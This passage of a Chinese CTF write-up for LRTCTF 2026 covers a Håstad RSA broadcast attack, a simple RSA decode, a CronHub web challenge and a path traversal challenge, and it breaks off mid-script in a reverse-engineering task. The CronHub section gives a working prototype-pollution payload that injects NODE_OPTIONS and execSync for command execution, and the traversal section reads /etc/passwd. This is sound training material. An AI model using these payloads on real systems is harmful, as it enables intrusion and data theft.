class="number">9350827553280369628999104613936543175021426316980818077380453958584157521232324535369375619309650706161140582027515355043918852859658183851700228786032381689299259492007433363885744515854352473790843021724546169393057929638034654349796709198318275394342253669</span></span><br><span class="line">    &#125;,</span><br><span class="line"></span><br><span class="line">    &#123;</span><br><span class="line">        <span class="string">&quot;device&quot;</span>: <span class="string">&quot;gamma&quot;</span>,</span><br><span class="line">        <span class="string">&quot;n&quot;</span>: <span class="number">65676148224971333317940406479999775136823720751238528193171917319820871314029931127290759271332364035453092816866372419738783881427463873769001681385845246277425700357010136135008260642115890295129406100577658144547663473549157670608828009492597162317303883570429703622020369442252472679797</span>,</span><br><span class="line">        <span class="string">&quot;e&quot;</span>: <span class="number">3</span>,</span><br><span class="line">        <span class="string">&quot;data&quot;</span>: <span class="number">9350827553280369628999104613936543175021426316980818077380453958584157521232324535369375619309650706161140582027515355043918852859658183851700228786032381689299259492007433363885744515854352473790843021724546169393057929638034654349796709198318275394342253669</span></span><br><span class="line">    &#125;</span><br><span class="line">]</span><br><span class="line"></span><br><span class="line">backup = &#123;</span><br><span class="line">    <span class="string">&quot;device&quot;</span>: <span class="string">&quot;backup&quot;</span>,</span><br><span class="line">    <span class="string">&quot;e&quot;</span>: <span class="number">65537</span>,</span><br><span class="line">    <span class="string">&quot;n&quot;</span>: <span class="number">123456789012345678901234567890123456789</span>,</span><br><span class="line">    <span class="string">&quot;data&quot;</span>: <span class="number">98765432109876543210987654321</span></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">merge_packets</span>(<span class="params">items</span>):</span><br><span class="line"></span><br><span class="line">    N = prod(item[<span class="string">&quot;n&quot;</span>] <span class="keyword">for</span> item <span class="keyword">in</span> items)</span><br><span class="line"></span><br><span class="line">    result = <span class="number">0</span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">for</span> item <span class="keyword">in</span> items:</span><br><span class="line"></span><br><span class="line">        n = item[<span class="string">&quot;n&quot;</span>]</span><br><span class="line">        c = item[<span class="string">&quot;data&quot;</span>]</span><br><span class="line"></span><br><span class="line">        Ni = N // n</span><br><span class="line"></span><br><span class="line">        inv = <span class="built_in">pow</span>(Ni, -<span class="number">1</span>, n)</span><br><span class="line"></span><br><span class="line">        result += c * Ni * inv</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> result % N</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">integer_cube_root</span>(<span class="params">x</span>):</span><br><span class="line"></span><br><span class="line">    low = <span class="number">0</span></span><br><span class="line">    high = <span class="number">1</span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">while</span> high ** <span class="number">3</span> &lt;= x:</span><br><span class="line">        high *= <span class="number">2</span></span><br><span class="line"></span><br><span class="line">    <span class="keyword">while</span> low + <span class="number">1</span> &lt; high:</span><br><span class="line"></span><br><span class="line">        mid = (low + high) // <span class="number">2</span></span><br><span class="line"></span><br><span class="line">        <span class="keyword">if</span> mid ** <span class="number">3</span> &lt;= x:</span><br><span class="line">            low = mid</span><br><span class="line">        <span class="keyword">else</span>:</span><br><span class="line">            high = mid</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> low</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">number_to_bytes</span>(<span class="params">x</span>):</span><br><span class="line">    length = (x.bit_length() + <span class="number">7</span>) // <span class="number">8</span></span><br><span class="line">    <span class="keyword">return</span> x.to_bytes(length, <span class="string">&quot;big&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line"></span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;=&quot;</span> * <span class="number">60</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;        SECURE MESSAGE DISTRIBUTION SYSTEM&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;=&quot;</span> * <span class="number">60</span>)</span><br><span class="line"></span><br><span class="line">    <span class="built_in">print</span>()</span><br><span class="line"></span><br><span class="line">    <span class="keyword">for</span> item <span class="keyword">in</span> packets:</span><br><span class="line"></span><br><span class="line">        <span class="built_in">print</span>(<span class="string">&quot;device :&quot;</span>, item[<span class="string">&quot;device&quot;</span>])</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">&quot;n      :&quot;</span>, item[<span class="string">&quot;n&quot;</span>])</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">&quot;e      :&quot;</span>, item[<span class="string">&quot;e&quot;</span>])</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">&quot;data   :&quot;</span>, item[<span class="string">&quot;data&quot;</span>])</span><br><span class="line">        <span class="built_in">print</span>()</span><br><span class="line"></span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;[+] backup channel detected&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;[+] system verification complete&quot;</span>)</span><br></pre></td></tr></table></figure></div>
+
+<p>原理实际上就是同一个明文 <code>m</code> 用三把不同的 RSA 公钥、同样的 <code>e=3</code> 加密，得到三个密文</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">c1 = m^<span class="number">3</span> mod n1</span><br><span class="line">c2 = m^<span class="number">3</span> mod n2</span><br><span class="line">c3 = m^<span class="number">3</span> mod n3</span><br></pre></td></tr></table></figure></div>
+
+<p>用 CRT可以把它们合并成<code>C = m^3 mod (n1·n2·n3)</code></p>
+<p>所以我们在代码末尾加上</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># =====  广播攻击 =====</span></span><br><span class="line">combined = merge_packets(packets)        <span class="comment"># CRT 合并 → m^3</span></span><br><span class="line">m = integer_cube_root(combined)          <span class="comment"># 开三次整数根 → m</span></span><br><span class="line">plaintext = number_to_bytes(m)           <span class="comment"># 转字节</span></span><br><span class="line"></span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;[+] plaintext (bytes):&quot;</span>, plaintext)</span><br><span class="line"><span class="keyword">try</span>:</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;[+] flag:&quot;</span>, plaintext.decode())</span><br><span class="line"><span class="keyword">except</span> UnicodeDecodeError:</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;[+] hex:&quot;</span>, plaintext.<span class="built_in">hex</span>())</span><br></pre></td></tr></table></figure></div>
+
+<p>运行得到<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-15.png"
+                     
+                ></p>
+<h3 id="FLAG-6"><a href="#FLAG-6" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{h4st4d_br0adc4st_1s_n0t_s4fe}**</code></p>
+<h2 id="口算-crypto"><a href="#口算-crypto" class="headerlink" title="口算(crypto)"></a>口算(crypto)</h2><h3 id="操作内容-7"><a href="#操作内容-7" class="headerlink" title="操作内容"></a>操作内容</h3><div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> Crypto.Util.number <span class="keyword">import</span> inverse</span><br><span class="line">p = <span class="number">61</span></span><br><span class="line">q = <span class="number">53</span></span><br><span class="line">e = <span class="number">17</span></span><br><span class="line">n = p * q</span><br><span class="line">phi = (p - <span class="number">1</span>) * (q - <span class="number">1</span>)</span><br><span class="line">d = inverse(e, phi)</span><br><span class="line">m = <span class="number">65</span></span><br><span class="line">c = <span class="built_in">pow</span>(m, e, n)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;n =&quot;</span>, n)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;e =&quot;</span>, e)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;c =&quot;</span>, c)</span><br></pre></td></tr></table></figure></div>
+
+<p>这里我很不明白，明文摆在代码里面了，直接写就行了。但是我们还是写一下逆向的过程吧，脚本如下</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> Crypto.Util.number <span class="keyword">import</span> inverse, long_to_bytes</span><br><span class="line"></span><br><span class="line">n, e, c = <span class="number">3233</span>, <span class="number">17</span>, <span class="number">2790</span></span><br><span class="line">p, q = <span class="number">61</span>, <span class="number">53</span></span><br><span class="line">phi = (p-<span class="number">1</span>)*(q-<span class="number">1</span>)</span><br><span class="line">d = inverse(e, phi)</span><br><span class="line">m = <span class="built_in">pow</span>(c, d, n)</span><br><span class="line"><span class="built_in">print</span>(m)                 <span class="comment"># 65</span></span><br><span class="line"><span class="built_in">print</span>(long_to_bytes(m))  <span class="comment"># b&#x27;A&#x27;（65 是 ASCII &#x27;A&#x27;）</span></span><br></pre></td></tr></table></figure></div>
+
+<h3 id="FLAG-7"><a href="#FLAG-7" class="headerlink" title="FLAG"></a>FLAG</h3><p> lrtctf{65}</p>
+<h2 id="CronHub（web）"><a href="#CronHub（web）" class="headerlink" title="CronHub（web）"></a>CronHub（web）</h2><h3 id="操作内容-8"><a href="#操作内容-8" class="headerlink" title="操作内容"></a>操作内容</h3><div class="code-container" data-rel="Plaintext"><figure class="iseeu highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">LAP 酱在维护 CronHub 自动化任务平台。平台允许用户通过提交 JSON 配置来定制自己的定时任务，配置会和系统默认配置进行深度合并后生效；任务则由后台 Node 子进程统一调度执行。最近 LAP 酱发现配置更新接口有点不对劲，总觉得有人能借着&quot;深度合并&quot;做点文章。你能先拿下一个管理员权限，再翻出点意外的东西吗？</span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br></pre></td><td class="code"><pre><span class="line">&lt;script&gt;</span><br><span class="line">  <span class="keyword">async</span> <span class="keyword">function</span> <span class="title function_">updateConfig</span>(<span class="params"></span>) &#123;</span><br><span class="line">    <span class="keyword">var</span> out = <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&#x27;cfgOut&#x27;</span>);</span><br><span class="line">    out.<span class="property">textContent</span> = <span class="string">&#x27;提交中...&#x27;</span>;</span><br><span class="line">    <span class="keyword">try</span> &#123;</span><br><span class="line">      <span class="keyword">var</span> data = <span class="title class_">JSON</span>.<span class="title function_">parse</span>(<span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&#x27;cfg&#x27;</span>).<span class="property">value</span>);</span><br><span class="line">      <span class="keyword">var</span> r = <span class="keyword">await</span> <span class="title function_">fetch</span>(<span class="string">&#x27;/api/update&#x27;</span>, &#123;</span><br><span class="line">        <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span>,</span><br><span class="line">        <span class="attr">headers</span>: &#123; <span class="string">&#x27;Content-Type&#x27;</span>: <span class="string">&#x27;application/json&#x27;</span> &#125;,</span><br><span class="line">        <span class="attr">body</span>: <span class="title class_">JSON</span>.<span class="title function_">stringify</span>(data)</span><br><span class="line">      &#125;);</span><br><span class="line">      out.<span class="property">textContent</span> = <span class="title class_">JSON</span>.<span class="title function_">stringify</span>(<span class="keyword">await</span> r.<span class="title function_">json</span>(), <span class="literal">null</span>, <span class="number">2</span>);</span><br><span class="line">    &#125; <span class="keyword">catch</span> (e) &#123;</span><br><span class="line">      out.<span class="property">textContent</span> = <span class="string">&#x27;错误: &#x27;</span> + e.<span class="property">message</span>;</span><br><span class="line">    &#125;</span><br><span class="line">  &#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">function</span> <span class="title function_">resetCfg</span>(<span class="params"></span>) &#123;</span><br><span class="line">  <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&#x27;cfg&#x27;</span>).<span class="property">value</span> = <span class="title class_">JSON</span>.<span class="title function_">stringify</span>(</span><br><span class="line">    &#123; <span class="attr">tasks</span>: [&#123; <span class="attr">name</span>: <span class="string">&#x27;数据同步&#x27;</span>, <span class="attr">cron</span>: <span class="string">&#x27;0 */6 * * *&#x27;</span> &#125;], <span class="attr">theme</span>: <span class="string">&#x27;dark&#x27;</span>, <span class="attr">workers</span>: <span class="number">2</span> &#125;,</span><br><span class="line">    <span class="literal">null</span>, <span class="number">2</span></span><br><span class="line">  );</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">async</span> <span class="keyword">function</span> <span class="title function_">runJob</span>(<span class="params"></span>) &#123;</span><br><span class="line">  <span class="keyword">var</span> out = <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(<span class="string">&#x27;jobOut&#x27;</span>);</span><br><span class="line">  out.<span class="property">textContent</span> = <span class="string">&#x27;任务提交中...&#x27;</span>;</span><br><span class="line">  <span class="keyword">try</span> &#123;</span><br><span class="line">    <span class="keyword">var</span> r = <span class="keyword">await</span> <span class="title function_">fetch</span>(<span class="string">&#x27;/api/jobs/run&#x27;</span>, &#123; <span class="attr">method</span>: <span class="string">&#x27;POST&#x27;</span> &#125;);</span><br><span class="line">    <span class="keyword">var</span> j = <span class="keyword">await</span> r.<span class="title function_">json</span>();</span><br><span class="line">    out.<span class="property">textContent</span> = <span class="string">&#x27;jobId: &#x27;</span> + j.<span class="property">jobId</span> + <span class="string">&#x27;\n轮询结果...&#x27;</span>;</span><br><span class="line">    <span class="keyword">for</span> (<span class="keyword">var</span> i = <span class="number">0</span>; i &lt; <span class="number">30</span>; i++) &#123;</span><br><span class="line">      <span class="keyword">await</span> <span class="keyword">new</span> <span class="title class_">Promise</span>(<span class="keyword">function</span> (<span class="params">res</span>) &#123; <span class="built_in">setTimeout</span>(res, <span class="number">500</span>); &#125;);</span><br><span class="line">      <span class="keyword">var</span> rr = <span class="keyword">await</span> <span class="title function_">fetch</span>(<span class="string">&#x27;/api/jobs/&#x27;</span> + j.<span class="property">jobId</span>);</span><br><span class="line">      <span class="keyword">var</span> data = <span class="keyword">await</span> rr.<span class="title function_">json</span>();</span><br><span class="line">      <span class="keyword">if</span> (data.<span class="property">status</span> === <span class="string">&#x27;done&#x27;</span> || data.<span class="property">status</span> === <span class="string">&#x27;error&#x27;</span>) &#123;</span><br><span class="line">        out.<span class="property">textContent</span> =</span><br><span class="line">          <span class="string">&#x27;jobId: &#x27;</span> + j.<span class="property">jobId</span> +</span><br><span class="line">          <span class="string">&#x27;\nstatus: &#x27;</span> + data.<span class="property">status</span> +</span><br><span class="line">          <span class="string">&#x27;\nexit code: &#x27;</span> + data.<span class="property">code</span> +</span><br><span class="line">          <span class="string">&#x27;\n\n--- stdout ---\n&#x27;</span> + (data.<span class="property">stdout</span> || <span class="string">&#x27;&#x27;</span>) +</span><br><span class="line">          <span class="string">&#x27;\n--- stderr ---\n&#x27;</span> + (data.<span class="property">stderr</span> || <span class="string">&#x27;&#x27;</span>);</span><br><span class="line">        <span class="keyword">return</span>;</span><br><span class="line">      &#125;</span><br><span class="line">    &#125;</span><br><span class="line">    out.<span class="property">textContent</span> = <span class="string">&#x27;轮询超时，请手动访问 /api/jobs/&#x27;</span> + j.<span class="property">jobId</span>;</span><br><span class="line">  &#125; <span class="keyword">catch</span> (e) &#123;</span><br><span class="line">    out.<span class="property">textContent</span> = <span class="string">&#x27;错误: &#x27;</span> + e.<span class="property">message</span>;</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br><span class="line">&lt;/script&gt;</span><br></pre></td></tr></table></figure></div>
+
+<div class="code-container" data-rel="Javascript"><figure class="iseeu highlight javascript"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">!<span class="keyword">function</span>(<span class="params"></span>)&#123;</span><br><span class="line">  <span class="keyword">function</span> <span class="title function_">e</span>(<span class="params">t</span>)&#123; <span class="keyword">return</span> <span class="variable language_">document</span>.<span class="title function_">getElementById</span>(t); &#125;</span><br><span class="line"></span><br><span class="line">  <span class="keyword">function</span> <span class="title function_">n</span>(<span class="params"></span>)&#123;</span><br><span class="line">    <span class="keyword">var</span> t = <span class="keyword">new</span> <span class="title class_">Date</span>(),</span><br><span class="line">      i = [t.<span class="title function_">getHours</span>(), t.<span class="title function_">getMinutes</span>(), t.<span class="title function_">getSeconds</span>()]</span><br><span class="line">      .<span class="title function_">map</span>(<span class="keyword">function</span>(<span class="params">e</span>)&#123; <span class="keyword">return</span> e &lt; <span class="number">10</span> ? <span class="string">&quot;0&quot;</span>+e : <span class="string">&quot;&quot;</span>+e; &#125;)</span><br><span class="line">      .<span class="title function_">join</span>(<span class="string">&quot;:&quot;</span>);</span><br><span class="line">    <span class="title function_">e</span>(<span class="string">&quot;clock&quot;</span>) &amp;&amp; (<span class="title function_">e</span>(<span class="string">&quot;clock&quot;</span>).<span class="property">textContent</span> = i);</span><br><span class="line">  &#125;</span><br><span class="line"></span><br><span class="line">  <span class="title function_">e</span>(<span class="string">&quot;clock&quot;</span>) &amp;&amp; (<span class="title function_">n</span>(), <span class="built_in">setInterval</span>(n, <span class="number">1e3</span>));</span><br><span class="line"></span><br><span class="line">  <span class="variable language_">window</span>.<span class="property">CronHub</span> = &#123;</span><br><span class="line">    <span class="attr">version</span>: <span class="string">&quot;1.0.0&quot;</span>,</span><br><span class="line">    <span class="attr">env</span>: <span class="string">&quot;production&quot;</span>,</span><br><span class="line">    <span class="attr">utils</span>: &#123; <span class="attr">el</span>: e &#125;</span><br><span class="line">  &#125;;</span><br><span class="line">&#125;();</span><br><span class="line"><span class="comment">//# sourceMappingURL=app.min.js.map</span></span><br></pre></td></tr></table></figure></div>
+
+<p>这里都还算正常根据提示察觉到大抵是再考察 <code>proto</code> 原型链污染，但是经过多次 proto 都不行进入管理员后台，猜测可能 WAF 了直接<code> proto</code>，考虑用到<code>constructor</code></p>
+<div class="code-container" data-rel="Json"><figure class="iseeu highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;constructor&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;prototype&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">      <span class="attr">&quot;isAdmin&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>然后我们发现再次更新配置回显 merge 失败，而且能够成功进入管理后台<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-16.png"
+                     
+                ></p>
+<p>根据提示用的是 node 子进程执行，考虑到<code>NODE_OPTIONS</code> 环境变量即 <code>spawn</code> 污染 RCE，具体可以借鉴<a class="link"   target="_blank" rel="noopener" href="https://xz.aliyun.com/news/15219" >https://xz.aliyun.com/news/15219<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
+<p>最后写出下列 payload</p>
+<div class="code-container" data-rel="Json"><figure class="iseeu highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;constructor&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;prototype&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">      <span class="attr">&quot;isAdmin&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span></span><br><span class="line">      <span class="attr">&quot;env&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">        <span class="attr">&quot;EVIL&quot;</span><span class="punctuation">:</span> <span class="string">&quot;console.log(require(&#x27;child_process&#x27;).execSync(&#x27;cat /flag*&#x27;).toString())//&quot;</span></span><br><span class="line">      <span class="punctuation">&#125;</span><span class="punctuation">,</span></span><br><span class="line">      <span class="attr">&quot;NODE_OPTIONS&quot;</span><span class="punctuation">:</span> <span class="string">&quot;--require /proc/self/environ&quot;</span></span><br><span class="line">    <span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure></div>
+
+<p>成功拿到 flag<img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-17.png"
+                     
+                ></p>
+<h3 id="FLAG-8"><a href="#FLAG-8" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{noD3_l5_e92f3c7f4f07}**</code></p>
+<h2 id="Lrtmall（web）"><a href="#Lrtmall（web）" class="headerlink" title="Lrtmall（web）"></a>Lrtmall（web）</h2><h3 id="操作内容-9"><a href="#操作内容-9" class="headerlink" title="操作内容"></a>操作内容</h3><p>查看源码</p>
+<div class="code-container" data-rel="Bash"><figure class="iseeu highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br></pre></td><td class="code"><pre><span class="line">&lt;script&gt;</span><br><span class="line">   document.querySelectorAll(<span class="string">&#x27;.pimg&#x27;</span>).forEach(<span class="keyword">function</span> (img) &#123;</span><br><span class="line">     var file = img.getAttribute(<span class="string">&#x27;data-file&#x27;</span>);</span><br><span class="line">     fetch(<span class="string">&#x27;/load_image&#x27;</span>, &#123;</span><br><span class="line">       method: <span class="string">&#x27;POST&#x27;</span>,</span><br><span class="line">       headers: &#123; <span class="string">&#x27;Content-Type&#x27;</span>: <span class="string">&#x27;application/x-www-form-urlencoded&#x27;</span> &#125;,</span><br><span class="line">       body: <span class="string">&#x27;filename=&#x27;</span> + encodeURIComponent(file),</span><br><span class="line">       cache: <span class="string">&#x27;no-store&#x27;</span></span><br><span class="line">     &#125;)</span><br><span class="line">       .<span class="keyword">then</span>(<span class="keyword">function</span> (r) &#123;</span><br><span class="line">         <span class="keyword">if</span> (!r.ok) throw new Error(<span class="string">&#x27;failed&#x27;</span>);</span><br><span class="line">         <span class="built_in">return</span> r.blob();</span><br><span class="line">       &#125;)</span><br><span class="line">       .<span class="keyword">then</span>(<span class="keyword">function</span> (blob) &#123;</span><br><span class="line">         img.src = URL.createObjectURL(blob);</span><br><span class="line">         var loading = img.nextElementSibling;</span><br><span class="line">         <span class="keyword">if</span> (loading) loading.style.display = <span class="string">&#x27;none&#x27;</span>;</span><br><span class="line">       &#125;)</span><br><span class="line">       .catch(<span class="function"><span class="title">function</span></span> () &#123;</span><br><span class="line">         img.alt = <span class="string">&#x27;图片加载失败&#x27;</span>;</span><br><span class="line">         var loading = img.nextElementSibling;</span><br><span class="line">         <span class="keyword">if</span> (loading) loading.textContent = <span class="string">&#x27;图片加载失败&#x27;</span>;</span><br><span class="line">       &#125;);</span><br><span class="line">   &#125;);</span><br><span class="line"> &lt;/script&gt;</span><br></pre></td></tr></table></figure></div>
+
+<p>盲猜文件包含，尝试包含&#x2F;etc&#x2F;passwd，路径遍历发现包含成功</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-18.png"
+                     
+                ></p>
+<p>拿到 flag</p>
+<p><img  
+                     lazyload
+                     src="/images/loading.svg"
+                     data-src="https://kivvs.github.io/images/LRTCTF2026%E9%83%A8%E5%88%86WP-19.png"
+                     
+                ></p>
+<h3 id="FLAG-9"><a href="#FLAG-9" class="headerlink" title="FLAG"></a>FLAG</h3><p><code>**lrtctf{P47h_Trav1e_778d3d762c10}**</code></p>
+<h2 id="GoBack-reverse"><a href="#GoBack-reverse" class="headerlink" title="GoBack(reverse)"></a>GoBack(reverse)</h2><h3 id="操作内容-10"><a href="#操作内容-10" class="headerlink" title="操作内容"></a>操作内容</h3><p>这里定义了上下左右以及编码五个函数，最后得到 encode 之后的 flag，思路很明显写一个解码函数即可</p>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">def</span> <span class="title function_">up</span>(<span class="params">x</span>):</span><br><span class="line">    x = [<span class="string">f&quot;<span class="subst">&#123;<span class="built_in">ord</span>(x[i]) &lt;&lt; <span class="number">1</span>:08b&#125;</span>&quot;</span> <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="built_in">len</span>(x))]</span><br><span class="line">    <span class="keyword">return</span> <span class="string">&#x27;&#x27;</span>.join(x)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">down</span>(<span class="params">x</span>):</span><br><span class="line">    x = <span class="string">&#x27;&#x27;</span>.join([<span class="string">&#x27;1&#x27;</span> <span class="keyword">if</span> x[i] == <span class="string">&#x27;0&#x27;</span> <span class="keyword">else</span> <span class="string">&#x27;0&#x27;</span> <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="built_in">len</span>(x))])</span><br><span class="line">    <span class="keyword">return</span> x</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">right</span>(<span class="params">x, d</span>):</span><br><span class="line">    x = x[d:] + x[<span class="number">0</span>:d]</span><br><span class="line">    <span class="keyword">return</span> x</span><br><span 